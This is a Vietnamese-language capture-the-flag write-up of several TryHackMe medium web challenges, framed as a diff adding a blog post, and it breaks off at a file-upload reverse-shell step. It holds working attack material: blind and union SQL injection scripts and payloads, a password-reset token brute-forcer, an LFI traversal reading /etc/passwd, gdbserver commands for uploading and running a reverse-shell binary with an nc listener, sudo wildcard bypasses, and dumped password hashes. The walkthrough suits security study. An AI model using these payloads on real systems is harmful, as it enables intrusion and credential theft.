@@ -1,0 +1,929 @@
+---
+title: "TryHackMe — Web Challenges Medium"
+description: "Write-up chi tiết các thử thách Web hạng Medium trên TryHackMe — bao gồm Prototype Pollution, DES Crypto bypass, Blind SQL Injection, SSRF, LFI, gdbserver RCE, SUID privilege escalation, file upload bypass và nhiều hơn nữa."
+date: "2026-08-31"
+category: "writeup"
+tags: ["tryhackme", "thm", "web", "medium", "prototype-pollution", "sqli", "ssrf", "lfi", "privilege-escalation", "suid", "file-upload"]
+thumbnail: ""
+external_link: ""
+---
+
+## THM – Free Web Challenge – Medium - Red
+
+## Fools Mate, Revenge
+
+Ứng dụng là một trò chơi cờ vua.
+
+![/images/writeups/thm-web-medium/image1.png](/images/writeups/thm-web-medium/image1.png)
+
+Khi kiểm tra mã nguồn của trang web, ta thấy cấu hình khởi tại bàn cờ bằng chuỗi FEN ( Forsyth-Edwards Notation, trạng thái bàn cờ ),
+
+![/images/writeups/thm-web-medium/image2.png](/images/writeups/thm-web-medium/image2.png)
+
+Giải thích FEN:
+
+Quân Trắng (Người chơi) có: Vua ở g1, Xe ở a1.
+
+Quân Đen (Máy) có: Vua ở g8, bị kẹt phía sau hàng phòng ngự bởi chính 3 quân Tốt ở f7, g7, h7.
+
+Giải pháp: Quân Xe Trắng từ a1 di chuyển thẳng lên a8 sẽ thực hiện đòn chiếu bí hàng cuối.
+
+Ngoài ra, file app.js còn cho ta thấy có 4 Endpoint:
+
+GET /api/state: Lấy trạng thái chuỗi FEN hiện tại của bàn cờ.
+
+POST /api/reset: Đặt lại ván cờ về trạng thái FEN ban đầu.
+
+```
+POST /api/move: Gửi nước đi do người chơi thực hiện dưới dạng đối tượng JSON: {"from": "a1", "to": "a8"}.
+POST /api/settings: Lưu tùy chỉnh giao diện (chủ đề, tốc độ hiệu ứng) vào phiên làm việc.
+
+```
+
+Vậy ta chỉ cần đưa quân xe từ a1-a8 là win, tuy nhiên:
+
+![/images/writeups/thm-web-medium/image3.png](/images/writeups/thm-web-medium/image3.png)
+
+Không có flag nào trả về, cùng phân tích response.
+
+![/images/writeups/thm-web-medium/image4.png](/images/writeups/thm-web-medium/image4.png)
+
+Biến locked trả về true, điều này cho thấy một ràng buộc về việc leak cờ, đoạn code phía back-end có thể như sau:
+
+```
+// Mô phỏng logic kiểm tra phần thưởng của máy chủ
+app.post('/api/move', (req, res) => {
+    let moveResult = board.makeMove(req.body.from, req.body.to);
+
+    if (moveResult.status === 'checkmate') {
+        // Cửa chặn kiểm tra thuộc tính unlocked trong session
+        if (req.session.config && req.session.config.unlocked === true) {
+            return res.json({ ok: true, status: 'checkmate', flag: process.env.FLAG });
+        } else {
+            return res.json({
+                ok: true,
+                status: 'checkmate',
+                winner: 'white',
+                locked: true,
+                reason: 'reward gate closed: session.config.unlocked is not set'
+            });
+        }
+    }
+});
+```
+
+Ở đây ta cần thay đổi giá trị của thuộc tính unlocked về True, việc giao tiếp giữa client và server bằng đối tượng json khiến ta liên tưởng đến bug protype pollution.
+
+Vậy nơi inject nằm ở đâu ?, chính là endpoint /api/setting.
+
+![/images/writeups/thm-web-medium/image5.png](/images/writeups/thm-web-medium/image5.png)
+
+Vậy ta chỉ cần inject vào prototype thuộc tính "unlocked": true. 
+
+![/images/writeups/thm-web-medium/image6.png](/images/writeups/thm-web-medium/image6.png)
+
+Sau đó chạy lại nước đi a1-a8.
+
+![/images/writeups/thm-web-medium/image7.png](/images/writeups/thm-web-medium/image7.png)
+
+## Crypto Failures
+
+Thử thách chỉ cung cấp địa chỉ ip.
+
+Đầu tiên ta recon bằng nmap để tìm các dịch vụ mở.
+
+![/images/writeups/thm-web-medium/image8.png](/images/writeups/thm-web-medium/image8.png)
+
+Truy cập vào cổng 80 thì ta nhận được thông điệp.
+
+![/images/writeups/thm-web-medium/image9.png](/images/writeups/thm-web-medium/image9.png)
+
+Tuy nhiên trong source có data leak.
+
+![/images/writeups/thm-web-medium/image10.png](/images/writeups/thm-web-medium/image10.png)
+
+Ta thử recon tìm file.bak bằng gobuster.
+
+![/images/writeups/thm-web-medium/image11.png](/images/writeups/thm-web-medium/image11.png)
+
+Đã tìm thấy, thử truy cập /index.php.bak.
+
+![/images/writeups/thm-web-medium/image12.png](/images/writeups/thm-web-medium/image12.png)
+
+Để lấy được flag 1, ta cần có cookie của admin và hàm verify() trả về True.
+
+Cùng phân tích cơ chế tạo cookie.
+
+![/images/writeups/thm-web-medium/image13.png](/images/writeups/thm-web-medium/image13.png)
+
+
+
+Hàm crypt() truyền vào salt có độ dài 2 ký tự, khi này sẽ sử dụng DES, đây là một thuật toán yếu.
+
+![/images/writeups/thm-web-medium/image14.png](/images/writeups/thm-web-medium/image14.png)
+
+Hàm make_secure_cookie() cắt chuỗi dữ liệu gốc thành từng khối cố định 8 bytes (str_split($text, 8)). Mỗi khối này được mã hóa hoàn toàn độc lập với cùng một giá trị salt.
+
+![/images/writeups/thm-web-medium/image15.png](/images/writeups/thm-web-medium/image15.png)
+
+Giá trị salt gồm 2 ký tự ngẫu nhiên được đính trực tiếp vào phần đầu của chuỗi kết quả trả về trong cookie (secure_cookie), giúp ta dễ dàng thu thập.
+
+Do tính chất mã hóa độc lập từng khối (tương tự chế độ ECB), nếu chúng ta thay đổi hoặc hoán đổi vị trí của một khối mà không làm ảnh hưởng đến các khối khác, hệ thống vẫn giải mã và chấp nhận nếu cấu trúc khối đó hợp lệ.
+
+Kịch bản khai thác:
+
+Đầu tiên ta lấy cokie của người dùng thường.
+
+![/images/writeups/thm-web-medium/image16.png](/images/writeups/thm-web-medium/image16.png)
+
+Salt ở đây là RG.
+
+Dữ liệu đưa vào mã hoá có cấu trúc [user]:[User-Agent]:[SECRET_KEY]. Ta cần cấu hình cho User agent đủ 8 ký tự, đó là guest:BB. Khi này chuỗi của khối 1 là guest:BB.
+
+Ta sẽ gửi request đi để nhận được cookie mới.
+
+![/images/writeups/thm-web-medium/image17.png](/images/writeups/thm-web-medium/image17.png)
+
+Salt ở đây là dU, ta sẽ đổi payload khối 1 thành admin:BB, dùng python để tạo mã băm với salt dU.
+
+![/images/writeups/thm-web-medium/image18.png](/images/writeups/thm-web-medium/image18.png)
+
+Tiếp theo, ta sẽ thay thế 13 ký tự vừa băm được vào 13 ký tự đầu của cookie nhận được ở response trên và gửi lại request với user admin.
+
+![/images/writeups/thm-web-medium/image19.png](/images/writeups/thm-web-medium/image19.png)
+
+## Prioritise
+
+Trang web là một trang to-do-list.
+Trang web có hiển thị nội dung nhập vào, ta liên tưởng đến Stored XSS.
+
+![/images/writeups/thm-web-medium/image20.png](/images/writeups/thm-web-medium/image20.png)
+
+![/images/writeups/thm-web-medium/image21.png](/images/writeups/thm-web-medium/image21.png)
+
+Không thành công !
+
+Khi tìm các enpoint của app, ta thấy tham số order của chức năng sort có thể bị SQLI.
+
+Tuy nhiên khi nhập dấu nháy thì ta nhận được phản hồi giống hệt nhau.
+
+![/images/writeups/thm-web-medium/image22.png](/images/writeups/thm-web-medium/image22.png)
+
+Có thể đây là Blind-SQL. Ta sẽ kiểm thử chính xác hơn bằng payload (CASE WHEN (1=1) THEN date ELSE title END), gán cho tham số order. Nếu có SQLI thì sẽ nhận được danh sách các công việc đã sort theo date.
+
+![/images/writeups/thm-web-medium/image23.png](/images/writeups/thm-web-medium/image23.png)
+
+Vậy là trang web đã bị SQLI theo dạng Boolean-based SQL.
+
+Tiếp theo ta sẽ thực hiện Data Extraction, lợi dụng kết quả trả về là sort theo title ( ĐÚNG ), hay sort theo date ( SAI ), ta sẽ viết một script để brute force ra lần lượt tên bảng, tên cột.
+
+Script tìm tên các bảng:
+
+```
+import requests as req
+import string
+import concurrent.futures
+
+url = 'http://10.48.171.120/?order='
+yes = req.get(url + "title").text
+
+def get_table_at_offset(offset):
+    def check(counter, c, current_table):
+        query = f'(CASE WHEN SUBSTR((SELECT name FROM sqlite_master WHERE type="table" AND name NOT LIKE "sqlite_%" LIMIT 1 OFFSET {offset}),1,{counter})="{current_table + c}" THEN title ELSE date END)'
+        try:
+            res = req.get(url + query, timeout=5).text
+            if res == yes:
+                return c
+        except Exception:
+            pass
+        return None
+
+    table_name = ""
+    counter = 1
+    chars = string.ascii_lowercase + string.ascii_uppercase + string.digits + "_-"
+
+    with concurrent.futures.ThreadPoolExecutor(max_workers=20) as executor:
+        while True:
+            results = [executor.submit(check, counter, c, table_name) for c in chars]
+            found = False
+            for future in concurrent.futures.as_completed(results):
+                result = future.result()
+                if result and not found:
+                    counter += 1
+                    table_name += result
+                    found = True
+                    break
+            if not found:
+                break
+    return table_name
+
+print("[+] Dang kiem tra danh sach TAT CA CAC BANG trong Database...")
+tables = []
+offset = 0
+while True:
+    t_name = get_table_at_offset(offset)
+    if not t_name:
+        break
+    tables.append(t_name)
+    print(f"[+] Bang thu {offset + 1}: {t_name}")
+    offset += 1
+
+print(f"\n[!] Tong cong trong Database co {len(tables)} bang: {tables}")
+
+
+```
+
+![/images/writeups/thm-web-medium/image24.png](/images/writeups/thm-web-medium/image24.png)
+
+Script tìm tên các cột trong bảng flag:
+
+```
+import requests as req
+import string
+import concurrent.futures
+
+url = 'http://10.48.171.120/?order='
+yes = req.get(url + "title").text
+
+def check_col(offset, counter, c, current):
+    # Lấy tên cột tại chỉ số OFFSET {offset}
+    query = f'(CASE WHEN SUBSTR((SELECT name FROM pragma_table_info("flag") LIMIT 1 OFFSET {offset}),1,{counter})="{current + c}" THEN title ELSE date END)'
+    try:
+        return c if req.get(url + query, timeout=5).text == yes else None
+    except:
+        return None
+
+columns = []
+chars = string.ascii_letters + string.digits + "_-"
+
+```
+
+# Duyệt từng cột theo offset (0, 1, 2...)
+
+```
+for offset in range(10): # Giả định tối đa 10 cột
+    col_name = ""
+    counter = 1
+    with concurrent.futures.ThreadPoolExecutor(max_workers=15) as ex:
+        while True:
+            futures = [ex.submit(check_col, offset, counter, c, col_name) for c in chars]
+            res = next((f.result() for f in concurrent.futures.as_completed(futures) if f.result()), None)
+            if res:
+                col_name += res
+                counter += 1
+            else:
+                break
+    if col_name:
+        columns.append(col_name)
+    else:
+        break # Đã hết danh sách cột
+
+print("[+] Danh sách tất cả các cột:", columns)
+
+
+```
+
+![/images/writeups/thm-web-medium/image25.png](/images/writeups/thm-web-medium/image25.png)
+
+Script lấy flag trong cột flag, bảng flag:
+
+```
+import requests as req
+import string
+import concurrent.futures
+
+url  = 'http://10.49.171.28//?order='
+yes = req.get(url+"title").text
+
+def check(counter,c):
+    query = f'(CASE WHEN (SELECT SUBSTRING(flag,1,{counter}) from flag)="{flag+c}" then title else date end)'
+    res = req.get(url+query).text
+    if(res==yes):
+        return c
+
+with concurrent.futures.ThreadPoolExecutor() as executor:
+    flag=""
+    counter = 1
+    chars = string.ascii_letters + string.digits + "{" + "}"
+    while(1):
+        results = [executor.submit(check, counter, c) for c in chars]
+
+        for future in concurrent.futures.as_completed(results):
+            result = future.result()
+            if(result):
+                counter+=1
+                flag+=result
+                print("[+] Current Flag is",flag)
+                if(flag[-1:]=="}"):
+                    exit()
+
+```
+
+![/images/writeups/thm-web-medium/image26.png](/images/writeups/thm-web-medium/image26.png)
+
+## Clocky
+
+Thử thách cung cấp cho một ip, kèm theo 6 flag cần tìm.
+
+![/images/writeups/thm-web-medium/image27.png](/images/writeups/thm-web-medium/image27.png)
+
+Sau khi recon, ta được 4 cổng đang hoạt động.
+
+![/images/writeups/thm-web-medium/image28.png](/images/writeups/thm-web-medium/image28.png)
+
+Tiếp tục recon với chế độ dò tìm phiên bản dịch vụ -sV và scrip
+
+```
+t -sC, ta lấy được cờ trong /robots.txt.
+```
+
+![/images/writeups/thm-web-medium/image29.png](/images/writeups/thm-web-medium/image29.png)
+
+![/images/writeups/thm-web-medium/image30.png](/images/writeups/thm-web-medium/image30.png)
+
+Ngoài ra, file này còn cho biết 3 định dạng file bị cấm đối với các công cụ tìm kiếm.
+
+Ta sẽ dùng gobuster để quét tìm các file dựa trên 3 định dạng bị cấm.
+
+![/images/writeups/thm-web-medium/image31.png](/images/writeups/thm-web-medium/image31.png)
+
+Tìm thấy file index.zip.
+
+Tải về và giải nén, ta được flag thứ 2.
+
+![/images/writeups/thm-web-medium/image32.png](/images/writeups/thm-web-medium/image32.png)
+
+![/images/writeups/thm-web-medium/image33.png](/images/writeups/thm-web-medium/image33.png)
+
+Ngoài ra, file zip còn chứa một file python mã nguồn.
+
+Phân tích file, ta thấy ứng dụng gồm 4 endpoint: /administrator, /forgot_password, /dashboard.
+
+Ngoài ra, trong các comment có tiết lộ tên của các dev là jane
+
+```
+ và clarice cùng với tài khoản DB là clocky_user.
+```
+
+![/images/writeups/thm-web-medium/image34.png](/images/writeups/thm-web-medium/image34.png)
+
+![/images/writeups/thm-web-medium/image35.png](/images/writeups/thm-web-medium/image35.png)
+
+Lỗ hổng nằm ở chức năng quên mật khẩu.
+
+![/images/writeups/thm-web-medium/image36.png](/images/writeups/thm-web-medium/image36.png)
+
+Phân tích chức năng này:
+
+Khi được gọi, hẹ thống lấy thời gian hiện tại qua hàm datetime.datetime.now().
+
+Chuỗi thời gian bị cắt 4 ký tự cuối bằng slicing [:-4]. Ví dụ chuỗi 2024-03-29 22:45:12.123456 -> 2024-03-29 22:45:12.12.
+
+Token được tạo bằng công thức SHA1(Thời gian đã cắt + “.” + tên người dùng).
+
+Điểm yếu ở đây là trang chủ / hiển thị thời gian thực của hệ thống.
+
+![/images/writeups/thm-web-medium/image37.png](/images/writeups/thm-web-medium/image37.png)
+
+Chuỗi này chưa có mili giây, vậy ta chỉ cần brute force giá trị mili giây ( từ 00-99 ) cùng với tên người dùng đã bị leak là sẽ lấy được token.
+
+Scripts khai thác:
+
+```
+import requests, hashlib, re, datetime
+
+URL = 'http://10.49.176.81:8080'
+USER = 'administrator'
+
+```
+
+# 1. Gửi request reset
+
+```
+requests.post(f"{URL}/forgot_password", data={'username': USER})
+
+```
+
+# 2. Lấy thời gian từ trang chủ
+
+```
+res = requests.get(URL).text
+time_str = re.search(r'The current time is (\d{4}-\d{2}-\d{2} \d{2}:\d{2}:\d{2})', res).group(1)
+base_time = datetime.datetime.strptime(time_str, "%Y-%m-%d %H:%M:%S")
+
+print(f"[*] Base Time: {time_str} -> Bắt đầu quét lùi 3 giây để chống trễ mạng...")
+
+```
+
+# 3. Quét lùi 3 giây (giây hiện tại, -1 giây, -2 giây)
+
+```
+found = False
+for offset in range(3):
+    check_time = base_time - datetime.timedelta(seconds=offset)
+    t_str = check_time.strftime("%Y-%m-%d %H:%M:%S")
+
+    # Duyệt 100 mili giây cho mỗi giây
+    for i in range(100):
+        token = hashlib.sha1(f"{t_str}.{i:02d} . {USER.upper()}".encode()).hexdigest()
+        link = f"{URL}/password_reset?token={token}"
+
+        if '<h2>Invalid token</h2>' not in requests.get(link).text:
+            print(f"\n[+] DONE! Tìm thấy ở giây: {t_str}.{i:02d}")
+            print(f"[+] Token: {token}")
+            print(f"[+] Link đổi pass: {link}")
+            found = True
+            break
+    if found: break
+else:
+    print("[-] Vẫn tạch. Hãy thử chạy lại lệnh một lần nữa!")
+```
+
+![/images/writeups/thm-web-medium/image38.png](/images/writeups/thm-web-medium/image38.png)
+
+Lấy được token. Tiến hành đổi mật khẩu và truy cập trang admin và lấy được cờ thứ 3.
+
+![/images/writeups/thm-web-medium/image39.png](/images/writeups/thm-web-medium/image39.png)
+
+![/images/writeups/thm-web-medium/image40.png](/images/writeups/thm-web-medium/image40.png)
+
+Tiếp tục khai thác các endpoint khác.
+
+Tại trang /dashboard của admin có một form nhập URL để lấy dữ liệu, điều này làm ta suy nghĩ đến SSRF Bug.
+
+Ta thử một vài payloads.
+
+![/images/writeups/thm-web-medium/image41.png](/images/writeups/thm-web-medium/image41.png)
+
+![/images/writeups/thm-web-medium/image42.png](/images/writeups/thm-web-medium/image42.png)
+
+Không có gì trả về !.
+
+Thử truy cập vào chính trang web.
+
+![/images/writeups/thm-web-medium/image43.png](/images/writeups/thm-web-medium/image43.png)
+
+Phản hồi cho thấy đã bị backlist.
+
+Ở đây ta sẽ sử dụng kỹ thuật URL Format Bypass, gọi về chính domain của trang web thay vì ip loopback.
+
+![/images/writeups/thm-web-medium/image44.png](/images/writeups/thm-web-medium/image44.png)
+
+Ta nhận về thông điệp `<h2>`Internal dev storage`</h2>`.
+
+Quay trở lại file robots.txt ban đầu. ta thấy dev đã cấm các công cụ tìm kiếm truy cập vào .sql.
+
+![/images/writeups/thm-web-medium/image45.png](/images/writeups/thm-web-medium/image45.png)
+
+Kết hợp với thông điệp trên, có thể thấy trang web đang lưu trữ file databae trên chính thư mục gốc. Sử dụng SSRF để kiểm tra http://clocky:80/database.sql:
+
+![/images/writeups/thm-web-medium/image46.png](/images/writeups/thm-web-medium/image46.png)
+
+Đã lấy được file DB kèm theo Flag số 4.
+
+Ngoài ra, file còn cho ta một mật khẩu của tài khoản nào đó.
+
+![/images/writeups/thm-web-medium/image47.png](/images/writeups/thm-web-medium/image47.png)
+
+Ta sẽ sử dụng hydra để tấn công dò mật khẩu, dựa trên các tài khoản đã tìm thấy trong source code ở giai đoạn trước.
+
+![/images/writeups/thm-web-medium/image48.png](/images/writeups/thm-web-medium/image48.png)
+
+![/images/writeups/thm-web-medium/image49.png](/images/writeups/thm-web-medium/image49.png)
+
+Đã lấy được mật khẩu của người dùng clarice. Thực hiện SSH vào tài khoản này và lấy được cờ số 5.
+
+![/images/writeups/thm-web-medium/image50.png](/images/writeups/thm-web-medium/image50.png)
+
+Sau khi vào được tài khoản của clarice, ta sẽ thực hiện Internal Enumeration.
+
+![/images/writeups/thm-web-medium/image51.png](/images/writeups/thm-web-medium/image51.png)
+
+Ta phát hiện được mật khẩu của user database clocky_user.
+
+Tiến hành đăng nhập vào cơ sở dữ liệu MySQL nội bộ, sau đó kiểm tra bảng dữ liệu của người dùng hệ thống trong MySQL với bộ cú pháp dành riêng cho ngôn ngữ này ( tham khảo trên HackTricks ).
+
+![/images/writeups/thm-web-medium/image52.png](/images/writeups/thm-web-medium/image52.png)
+
+Ta sẽ lấy ra 3 cột là user để xem các tài khoản, authentication_string để xem các mật khẩu đã được mã hoá, plugin để xem thuật toán mã hoá mà MySQL đang sử dụng.
+
+![/images/writeups/thm-web-medium/image53.png](/images/writeups/thm-web-medium/image53.png)
+
+Ta thấy hệ thống sử dụng plugin lạ là caching_sha2_password, định dạng chuỗi băm bắt đầu bằng $A$005...
+
+Sau khi tra cứu trên google với từ khoá "caching_sha2_password" extract hash hashcat, ta tìm thấy một repo có chưá thông tin về plugin này.
+
+![/images/writeups/thm-web-medium/image54.png](/images/writeups/thm-web-medium/image54.png)
+
+![/images/writeups/thm-web-medium/image55.png](/images/writeups/thm-web-medium/image55.png)
+
+Đây là bản tổng hợp, trích xuất lại toàn bộ các thông tin quan trọng từ các thảo luận chuyên sâu trên diễn đàn chính thức của Hashcat để tạo thành một bảng "Cheat Sheet" thực tế.
+
+Chạy payload trên, ta thu được hash chuẩn của mysql.
+
+![/images/writeups/thm-web-medium/image56.png](/images/writeups/thm-web-medium/image56.png)
+
+Bắt gặp tài khoản dev, ta sẽ dùng hashcat để brute-force mật khẩu của tài khoản này.
+
+![/images/writeups/thm-web-medium/image57.png](/images/writeups/thm-web-medium/image57.png)
+
+![/images/writeups/thm-web-medium/image58.png](/images/writeups/thm-web-medium/image58.png)
+
+Ta đã tìm được mật khẩu của dev là armadillo.
+
+Thông thường, dev sẽ sử dụng một mật khẩu cho nhiều tài khoản quan trọng, vậy trong đó có root không ?, ta sẽ thử leo lên root bằng tài mật khẩu vừa tìm được.
+
+![/images/writeups/thm-web-medium/image59.png](/images/writeups/thm-web-medium/image59.png)
+
+Thành công !, ta nhận được flag cuối cùng. 
+
+![/images/writeups/thm-web-medium/image60.png](/images/writeups/thm-web-medium/image60.png)
+
+## Airplane
+
+![/images/writeups/thm-web-medium/image61.png](/images/writeups/thm-web-medium/image61.png)
+
+Ta không truy cập được Target IP, điều này cho thấy cổng 80,443 không mở -> cần recon bằng nmap -> nmap -p- -T4 -Pn --unprivileged 10.49.186.76
+
+![/images/writeups/thm-web-medium/image62.png](/images/writeups/thm-web-medium/image62.png)
+
+Có 3 cổng là 22,8000 và một cổng lạ 6048.
+
+Tại cổng 8000 là một file index.html
+
+![/images/writeups/thm-web-medium/image63.png](/images/writeups/thm-web-medium/image63.png)
+
+Tham số page cho ta thấy có thể web bị LFI. Ta sẽ kiểm thử bằng kỹ thuật Directory Traversal. (http://airplane.thm:8000/?page=../../../../etc/passwd)
+
+![/images/writeups/thm-web-medium/image64.png](/images/writeups/thm-web-medium/image64.png)
+
+Lấy thành công file /etc/paswd. Ta xác định được 2 tài khoản người dùng là hudson và carlos có quyền login shell /bin/bash.
+
+![/images/writeups/thm-web-medium/image65.png](/images/writeups/thm-web-medium/image65.png)
+
+Tiếp theo ta sẽ xác định xem tiến trình web ở cổng 8000 đang chạy dưới quyền user nào bằg cách xem file /proc/self/environ bằng lỗi LFI -> http://airplane.thm:8000/?page=./../../../../proc/self/environ
+
+![/images/writeups/thm-web-medium/image66.png](/images/writeups/thm-web-medium/image66.png)
+
+Kết quả cho thấy HOME=/home/hudson, chứng tỏ nếu ta REC được thì sẽ có shell dưới quyền hudson.
+
+Tiếp đến, ta xác định được source code của web ở /app/app.py.
+
+![/images/writeups/thm-web-medium/image67.png](/images/writeups/thm-web-medium/image67.png)
+
+Tham số page được nối trực tiếp vào /static mà không có bước filter “../” nào, đây chính là nguyên nhân gây LFI mà ta vừa khai thác.
+
+Tiếp theo ta sẽ xác định dịch vụ nào đang chạy ở port 6048 tại file /proc/`<PID>`/cmdline. Ta sẽ Brute-force PID bằng FUZZ.
+
+![/images/writeups/thm-web-medium/image68.png](/images/writeups/thm-web-medium/image68.png)
+
+
+Xác định được dịch vụ đó là gdbserver, công cụ debug từ xa của GDB. Đây là một cấu hình nguy hiểm nếu mở ra ngoài, vì gdbserver cho phép upload và thực thi file nhị phân tùy ý từ xa.
+
+![/images/writeups/thm-web-medium/image69.png](/images/writeups/thm-web-medium/image69.png)
+
+Vậy ta sẽ uploads file binary reverse shell lên máy nạn nhân, cấp quyền thực thi cho nó và ấn lệnh Run để gdbserver thực thi file đó, từ đó lấy được shell, toàn bộ quá trình sử dụng Metasploit. ( Tham khảo cách thức này trên trang https://hacktricks.wiki/en/network-services-pentesting/pentesting-remote-gdbserver.html )
+
+![/images/writeups/thm-web-medium/image70.png](/images/writeups/thm-web-medium/image70.png)
+
+Mở terminal khác làm listener: nc -lnvp 4444.
+
+Rồi trong gdb:
+
+```
+target extended-remote <IP_target>:6048
+remote put binary.elf /home/hudson/binary.elf
+```
+
+set remote exec-file /home/hudson/binary.elf
+
+run
+
+![/images/writeups/thm-web-medium/image71.png](/images/writeups/thm-web-medium/image71.png)
+
+Kết nối thành công !
+
+Thực hiện các bước làm sạch shell cho dễ nhìn, tuy nhiên ta không thấy file user.txt cần tìm !.
+
+![/images/writeups/thm-web-medium/image72.png](/images/writeups/thm-web-medium/image72.png)
+
+Vậy có thể nó nằm ở carlos ?.
+
+Tiếp theo, ta sẽ tìm SUID binary trên hudson.
+
+![/images/writeups/thm-web-medium/image73.png](/images/writeups/thm-web-medium/image73.png)
+
+Phát hiện /usr/bin/find chạy dưới quyền carlos.
+
+Find là một công cụ tìm kiếm, tuy nhiên nó có hỗ trợ thực thi lệnh thông qua flag -exec. Ta sẽ khai thác thông qua flag này.
+
+![/images/writeups/thm-web-medium/image74.png](/images/writeups/thm-web-medium/image74.png)
+
+Thành công và lấy được flag đầu tiên.
+
+Tiếp theo, ta sẽ thiết lập cặp khoá SSH để ổn định shell của carlos, tránh việc shell tạm qua exploit find.
+
+![/images/writeups/thm-web-medium/image75.png](/images/writeups/thm-web-medium/image75.png)
+
+![/images/writeups/thm-web-medium/image76.png](/images/writeups/thm-web-medium/image76.png)
+
+![/images/writeups/thm-web-medium/image77.png](/images/writeups/thm-web-medium/image77.png)
+
+Kết nối thành công, đã ở carlos. Tiếp theo, ta kiểm tra quyền sudo của carlos.
+
+![/images/writeups/thm-web-medium/image78.png](/images/writeups/thm-web-medium/image78.png)
+
+Quan sát dòng cấu hình: carlos ALL=(ALL) NOPASSWD: /usr/bin/ruby /root/*.rb
+
+.Rule này áp dụng cho carlos, có thể chạy với bất kỳ quyền nào ( kể cả root ), không cần nhập mật khẩu khi dùng và chỉ cho phép chạy ruby khi tham số truyền vào khớp pattern /root/*.rb.
+
+Lỗ hổng nằm ở dấu wildcard, khi ta chỉ cần đáp ứng chuỗi path bắt đầu /root/ và kết thúc bằng .rb.
+
+Ta sẽ sử dụng path traversal để bypass rule này bằng chuỗi /root/../home/carlos/evil.rb.
+
+![/images/writeups/thm-web-medium/image79.png](/images/writeups/thm-web-medium/image79.png)
+
+Leo lên root thành công, lấy được flag thứ 2.
+
+![/images/writeups/thm-web-medium/image80.png](/images/writeups/thm-web-medium/image80.png)
+
+## Olympus
+
+Đây là giao diện của challenge.
+
+![/images/writeups/thm-web-medium/image81.png](/images/writeups/thm-web-medium/image81.png)
+
+Đầu tiên ta dùng nmap để quét các port mở trên mục tiêu.
+
+![/images/writeups/thm-web-medium/image82.png](/images/writeups/thm-web-medium/image82.png)
+
+Có thể thấy mục tiêu đang mở dịch vụ ssh và http.
+
+Tiếp tục dùng gobuster để quét các thư mục.
+
+![/images/writeups/thm-web-medium/image83.png](/images/writeups/thm-web-medium/image83.png)
+
+Dò ra một thư mục thuộc phiên bản cũ của trang web đang vận hành Victor CMS là /~webmaster.
+
+![/images/writeups/thm-web-medium/image84.png](/images/writeups/thm-web-medium/image84.png)
+
+Tra cứu Victor CMS trên exploit-db thì thấy nó bị SQLI ở chức năng tìm kiếm.
+
+![/images/writeups/thm-web-medium/image85.png](/images/writeups/thm-web-medium/image85.png)
+
+Ta xác thực điều này bằng cách nhập ‘ vào ô tìm kiếm.
+
+![/images/writeups/thm-web-medium/image86.png](/images/writeups/thm-web-medium/image86.png)
+
+Tiếp theo, ta khai thác bằng payload trên exploit-db: 1337'union+select+1,2,version(),database(),5,6,7,8,9,10 --
+
+![/images/writeups/thm-web-medium/image87.png](/images/writeups/thm-web-medium/image87.png)
+
+Lấy được thành công thông tin của hàm version().
+
+MySQL 8.0.41 
+
+Trên hệ điều hành Ubuntu 20.04.1
+
+Giờ ta có thể thay bằng các hàm khác để lấy thêm thông tin.
+
+```
+1337' union select 1,2,database(),4,5,6,7,8,9,10-- -
+```
+
+![/images/writeups/thm-web-medium/image88.png](/images/writeups/thm-web-medium/image88.png)
+
+Tên DB là olympus. Tiếp theo, dùng 1337' union select 1,2,group_concat(table_name),4,5,6,7,8,9,10 from information_schema.tables where table_schema='olympus'-- - để lấy ra tên các bảng.
+
+
+Xuất hiện bảng flag. Xem các cột của bảng này bằng 1337' union select 1,2,group_concat(column_name),4,5,6,7,8,9,10 from information_schema.columns where table_name='flag'-- -
+
+![/images/writeups/thm-web-medium/image89.png](/images/writeups/thm-web-medium/image89.png)
+
+![/images/writeups/thm-web-medium/image90.png](/images/writeups/thm-web-medium/image90.png)
+
+Sau đó dump nội dung bảng flag: 1337' union select 1,2,flag,4,5,6,7,8,9,10 from flag-- -
+
+![/images/writeups/thm-web-medium/image91.png](/images/writeups/thm-web-medium/image91.png)
+
+Đã lấy đc cờ đầu tiên. Tiếp theo, ta sẽ xem bảng user để lấy credential: 1337' union select 1,2,group_concat(column_name),4,5,6,7,8,9,10 from information_schema.columns where table_name='users' and table_schema='olympus'-- -
+
+![/images/writeups/thm-web-medium/image92.png](/images/writeups/thm-web-medium/image92.png)
+
+Tiếp tục dump toàn bộ dữ liệu user: 1337' union select 1,2,group_concat(user_name,0x3a,user_password,0x3a,randsalt,0x3a,user_role separator 0x0a),4,5,6,7,8,9,10 from users-- -
+
+Output sẽ có dạng: tên user + hash password + salt + vai trò.
+
+![/images/writeups/thm-web-medium/image93.png](/images/writeups/thm-web-medium/image93.png)
+
+Ta đã lấy được 3 tài khoản:
+
+prometheus : $2y$10$YC6uoMwK9VpB5QL513vfLu1RV2sgBf01c0lzPHcz1qK2EArDvnj3C :: User
+
+root   : $2y$10$1cs4XWc5yjVNsMb4CUBGJevEkIuWdZN3rsuKWHCc.FGtapBAfW.mK : dgas : Admin
+
+zeus       : $2y$10$cpJKDXh2wlAI5KlCsUaLCOnf0g5fiG0QSUS53zp/rOHMtaj6rT4lC : dgas : User
+
+Ta có thể thấy tài khoản root và zeus có thêm salt ‘dgas’ ở cuối, điều này khiến cho việc crack khó hơn nhiều, nên ta sẽ crack tài khoản prometheus bằng john.
+
+![/images/writeups/thm-web-medium/image94.png](/images/writeups/thm-web-medium/image94.png)
+
+![/images/writeups/thm-web-medium/image95.png](/images/writeups/thm-web-medium/image95.png)
+
+Tìm thấy mật khẩu của prometheus là summertime. Ta sẽ đăng nhập vào tài khoản này.
+
+![/images/writeups/thm-web-medium/image96.png](/images/writeups/thm-web-medium/image96.png)
+
+Tại danh sách user, ta phát hiện có domain mới chat.olympus.thm dành riêng cho root và zeus.
+
+![/images/writeups/thm-web-medium/image97.png](/images/writeups/thm-web-medium/image97.png)
+
+Ta sẽ thêm domain này vào file host của windows và truy cập domain mới.
+
+![/images/writeups/thm-web-medium/image98.png](/images/writeups/thm-web-medium/image98.png)
+
+![/images/writeups/thm-web-medium/image99.png](/images/writeups/thm-web-medium/image99.png)
+
+Ta thử đăng nhập bằng tài khoản prometheus và bắt gặp một web file uploads.
+
+![/images/writeups/thm-web-medium/image100.png](/images/writeups/thm-web-medium/image100.png)
+
+Dựa vào dòng tin nhắn “ The IT guy used a random file name function… “ có thể thấy khi ta upload, tên file sẽ bị đổi ngẫu nhiên.
+
+Ta sẽ thử khai thác lỗi file uploads này bằng PHP reverse shell.
+
